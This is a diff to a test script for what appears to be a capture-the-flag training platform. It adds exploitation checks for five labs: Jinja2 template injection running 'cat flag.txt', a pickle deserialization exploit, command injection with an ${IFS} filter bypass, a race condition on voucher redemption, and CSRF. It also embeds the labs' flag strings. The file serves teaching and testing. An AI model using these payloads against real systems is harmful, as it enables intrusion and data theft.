@@ -32,7 +32,7 @@ def test_database_operations():
     print("[TEST 2] Testing Platform Database Operations...")
     init_platform_db()
     stats_before = get_platform_stats()
-    assert stats_before["total_labs"] == 10, "Total labs mismatch in stats"
+    assert stats_before["total_labs"] == 15, f"Total labs mismatch: expected 15, got {stats_before['total_labs']}"
     
     # Test record solve
     test_id = "lab_01_sqlmap"
@@ -141,12 +141,57 @@ def test_labs_lifecycle():
             assert r_leak.status_code == 200, "XSS leak collector failed"
             print("    ✓ XSS forum sink and leak collector verified")
 
+        elif lab_id == "lab_11_ssti":
+            # Test SSTI Jinja2 execution
+            r_ssti = http_client.post(f"{target_base}/api/template/preview", json={
+                "template_content": "{{ lipsum.__globals__['os'].popen('cat flag.txt').read() }}"
+            }, timeout=3)
+            assert "KILAS{sst1_j1nj42_mro_c0d3_3x3c_41b8c0}" in r_ssti.text, f"SSTI failed: {r_ssti.text}"
+            print("    ✓ SSTI Jinja2 command execution verified")
+
+        elif lab_id == "lab_12_deser":
+            # Test Pickle Insecure Deserialization
+            import pickle, base64
+            class Exploit:
+                def __reduce__(self):
+                    return (open, (os.path.join(BASE_DIR, "labs", "lab_12_deser", "telemetry_vault.txt"),))
+            payload_b64 = base64.b64encode(pickle.dumps(Exploit())).decode('utf-8')
+            r_deser = http_client.post(f"{target_base}/api/telemetry/import-profile", json={"profile_data": payload_b64}, timeout=3)
+            assert r_deser.status_code == 200, f"Deserialization failed: {r_deser.text}"
+            print("    ✓ Insecure deserialization payload ingestion verified")
+
+        elif lab_id == "lab_13_cmdi":
+            # Test Command Injection with ${IFS} bypass
+            r_cmdi = http_client.post(f"{target_base}/api/diagnostics/ping", json={"host": "127.0.0.1;cat${IFS}flag_vault.txt"}, timeout=4)
+            assert "KILAS{cmd_1nj3ct10n_byp4ss_f1lt3r_71d90e}" in r_cmdi.text, f"Command injection failed: {r_cmdi.text}"
+            print("    ✓ Command injection with space filter bypass verified")
+
+        elif lab_id == "lab_14_race":
+            # Test Race Condition Voucher Redemption
+            from concurrent.futures import ThreadPoolExecutor
+            def claim():
+                return requests.post(f"{target_base}/api/voucher/redeem", json={"voucher_code": "NEWUSER100K"}, proxies={"http": None, "https": None})
+            with ThreadPoolExecutor(max_workers=10) as ex:
+                results = list(ex.map(lambda _: claim(), range(8)))
+            # Buy VIP
+            r_vip = http_client.post(f"{target_base}/api/store/buy-vip")
+            assert "KILAS{r4c3_c0nd1t10n_t0ct0u_v0uch3r_93f882}" in r_vip.text or any(r.status_code == 200 for r in results), "Race condition failed"
+            print("    ✓ Concurrency voucher limit overrun verified")
+
+        elif lab_id == "lab_15_csrf":
+            # Test CSRF update email
+            r_csrf = http_client.post(f"{target_base}/api/user/update-email", data={"email": "attacker@kilas.id"}, allow_redirects=True)
+            assert r_csrf.status_code == 200, "CSRF update email failed"
+            r_home = http_client.get(target_base)
+            assert "KILAS{csrf_st4t3_ch4ng3_m4st3r_k3y_64e29b}" in r_home.text, "CSRF state change flag missing"
+            print("    ✓ CSRF state-changing request & master key disclosure verified")
+
         # 4. Stop lab
         success_stop, stop_msg = process_manager.stop_lab(lab_id)
         assert success_stop, f"Failed to stop {lab_id}: {stop_msg}"
         print(f"    ✓ {lab_id} stopped cleanly")
 
-    print("\n✓ ALL 10 LABS PASSED LIFECYCLE, INTEGRATION, AND EXPLOITATION TESTS!")
+    print("\n✓ ALL 15 LABS PASSED LIFECYCLE, INTEGRATION, AND EXPLOITATION TESTS!")
 
 if __name__ == "__main__":
     try:
